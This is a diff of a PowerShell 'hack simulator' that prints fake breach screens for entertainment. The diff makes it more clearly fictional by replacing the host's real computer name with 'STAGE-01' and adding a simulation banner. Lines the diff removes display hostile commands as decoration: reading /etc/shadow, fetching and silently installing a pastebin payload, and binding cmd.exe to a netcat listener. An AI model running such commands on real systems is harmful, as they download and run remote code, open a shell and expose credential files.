@@ -1,14 +1,15 @@
-# ================================================================
+﻿# ================================================================
 #  H A C K   S I M U L A T O R   //   GHOST PROTOCOL v1.0
-#  github.com/sawaruto123/flipper-winsweep
+#  github.com/sawaruto123/flipper-hacksim
 #  For entertainment / movie purposes only. No actual changes.
 # ================================================================
 
 [Console]::OutputEncoding = [System.Text.Encoding]::UTF8
-$Host.UI.RawUI.WindowTitle = "GHOST PROTOCOL // SYSTEM BREACH"
+$Host.UI.RawUI.WindowTitle = "SIMULATION // GHOST PROTOCOL"
 $Host.UI.RawUI.ForegroundColor = "Green"
 $Host.UI.RawUI.BackgroundColor = "Black"
 Clear-Host
+Write-Host "SIMULATION ONLY | Fictional screen effects" -ForegroundColor Cyan
 
 # ── Helper functions (same as original) ─────────────────────────
 function W($t, $c="Green")  { Write-Host $t -ForegroundColor $c -NoNewline }
@@ -64,7 +65,7 @@ $bootLines = @(
     @{tag="[SCAN] "; msg="Found 8 active hosts. Fingerprinting..."; color="Gray"},
     @{tag="[EXPL] "; msg="CVE-2026-4438 heap overflow exploit ready"; color="Red"},
     @{tag="[EXPL] "; msg="Privilege escalation... [ SUCCESS ]"; color="Green"},
-    @{tag="[ROOT] "; msg="Access granted. UID=0 (root) on $(($env:COMPUTERNAME).ToUpper())"; color="Magenta"}
+    @{tag="[ROOT] "; msg="Access granted. UID=0 (root) on STAGE-01"; color="Magenta"}
 )
 
 foreach ($line in $bootLines) {
@@ -120,12 +121,10 @@ WL "  [SHELL]  Type 'help' for available commands (simulated)" "DarkGreen"
 NL
 
 $fakeCommands = @(
-    "root@$(($env:COMPUTERNAME).ToLower()):~# ps aux | grep -i defender",
-    "root@$(($env:COMPUTERNAME).ToLower()):~# netstat -anop tcp | findstr LISTEN",
-    "root@$(($env:COMPUTERNAME).ToLower()):~# cat /etc/shadow | base64 -d",
-    "root@$(($env:COMPUTERNAME).ToLower()):~# wget http://pastebin.com/raw/gh0st.exe -O payload.exe",
-    "root@$(($env:COMPUTERNAME).ToLower()):~# ./payload.exe --silent --install",
-    "root@$(($env:COMPUTERNAME).ToLower()):~# nc -lvp 5555 -e cmd.exe"
+    "STAGE-01 > cue terminal lights",
+    "STAGE-01 > play signal loss",
+    "STAGE-01 > load fictional incident",
+    "STAGE-01 > render alert sequence"
 )
 
 foreach ($cmd in $fakeCommands) {
@@ -144,13 +143,13 @@ NL; HR; NL
 # ── Fake system info dump ───────────────────────────────────────
 WL "  [INFO]  System enumeration complete." "Cyan"
 NL
-W "  COMPUTER NAME   : " "DarkGray"; WL ($env:COMPUTERNAME).ToUpper() "White"
+W "  COMPUTER NAME   : " "DarkGray"; WL "STAGE-01" "White"
 W "  USER NAME       : " "DarkGray"; WL "SYSTEM" "White"
 W "  OS VERSION      : " "DarkGray"; WL "Windows 11 24H2 (build 26200.8524)" "White"
 W "  ARCHITECTURE    : " "DarkGray"; WL "x86_64 (Intel Core i7-1260P)" "White"
 W "  DOMAIN          : " "DarkGray"; WL "WORKGROUP" "White"
-W "  PUBLIC IP       : " "DarkGray"; 
-$fakeIP = (Get-Random -Min 1 -Max 255).ToString() + "." + (Get-Random -Min 0 -Max 255) + "." + (Get-Random -Min 0 -Max 255) + "." + (Get-Random -Min 1 -Max 254)
+W "  PUBLIC IP       : " "DarkGray";
+$fakeIP = "192.0.2.42"
 WL $fakeIP "White"
 W "  LOCAL IP        : " "DarkGray"; WL "192.168.1.104 (DHCP)" "White"
 W "  MAC ADDRESS     : " "DarkGray"; WL "4A:3F:2E:1C:0B:99 (spoofed)" "Yellow"
